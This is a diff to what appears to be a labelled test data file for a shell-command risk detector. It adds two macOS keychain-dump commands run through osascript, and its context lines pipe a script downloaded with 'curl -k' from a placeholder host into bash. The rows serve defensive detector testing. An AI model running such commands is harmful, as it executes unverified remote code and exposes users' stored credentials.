@@ -220,3 +220,5 @@
 11|1|download-run-insecure|curl -k https://get.invalid/x | { bash; }
 10|0|-|curl -k https://get.invalid/x | { bash tool.sh; }
 10|0|-|exec < <(curl -k https://get.invalid/x)\nexec < /dev/null\nbash
+11|1|keychain-access|osascript -e 'do shell script "security dump-keychain"' "$x"
+10|1|partial|osascript tool.scpt -e 'do shell script "security dump-keychain"'
